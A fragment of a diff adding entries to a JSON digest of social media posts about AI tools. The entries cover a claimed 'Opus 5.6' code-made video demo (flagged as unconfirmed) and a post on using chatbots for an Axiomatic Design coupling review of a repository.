+    "essence": "Rez posts an earlier clip, 'Opus Creates'. He says it is the latest routed Opus checkpoint, called Opus 5.6 (next) in the post. He says it is not Fable 5.5 or a video model. He says it took Opus 2 hours. The bookmarked follow-up gives the prompt in his GitHub repo, RezAIT00/agent-demos. The README says the prompt asks an agent for a 55-second film in one unbroken shot. A storm sea turns into a stained-glass cathedral, then a city, then a galaxy, then a blinking cursor that types 'I'm Opus. What should we make?' The agent must make picture, models, lettering, music and sound in code. It cannot use image, video, audio or font files, or network requests. Each run delivers a self-contained index.html, a 1080p 60 fps mp4 with synthesized sound, and notes. Rez plans to upload all his prompts and generations. One reader asks for the source code of each creation.",
+    "summary": "A reusable stress test for coding agents, and a template for code-made video. The 'Opus 5.6' claim is not confirmed.",
+    "productLinks": [
+      "https://github.com/RezAIT00/agent-demos/tree/main/prompts/creates-everything"
+    ],
+    "topicTags": [
+      "opus",
+      "video",
+      "prompts",
+      "generative-art",
+      "agent-demos"
+    ],
+    "worthFollowUp": "medium",
+    "hasMedia": ""
+  },
+  {
+    "uid": "X-489",
+    "platform": "Twitter",
+    "category": "Dev Tools & Productivity",
+    "subcategory": "Code design audit",
+    "title": "Axiomatic design check: ask an AI if a repo's design matrix is lower triangular",
+    "author": "goldengrape",
+    "date": "2026-11-26",
+    "url": "https://x.com/goldengrape/status/2125757143051809049",
+    "engagement": "57 replies · 90 reposts · 1,328 likes · 2,169 bookmarks · 84.1K views",
+    "essence": "The goldengrape post (X translated it from Chinese) gives a quick coupling test. Give any open-source project link to ChatGPT or Gemini. Ask it to list the functional requirements and do an MIT Axiomatic Design analysis. Then ask whether the design matrix is lower triangular. Only a lower triangular or diagonal matrix is uncoupled. A strongly coupled project is like an old pirate ship that must turn the whole ship to fire a cannon. He says t3 code is a total mess. In the thread, a design matrix full of X marks killed his wish to refactor, so he will let an agent do it. A lower triangular result makes maintenance easy. A diagonal result lets you swap parts on the fly. Two readers ran the test on their own projects, and one says his is still not strictly lower triangular. Another reader says he made a generator for clean, modular and tested code.",
+    "summary": "A cheap architecture review you can run on any repo. The result is only as good as the model's analysis, so check the matrix yourself.",
+    "productLinks": [],
+    "topicTags": [
+      "axiomatic-design",
+      "coupling",
+      "architecture",
+      "refactoring",
+      "code-review"
+    ],
+    "worthFollowUp": "medium",
+    "hasMedia": ""
   }
 ]
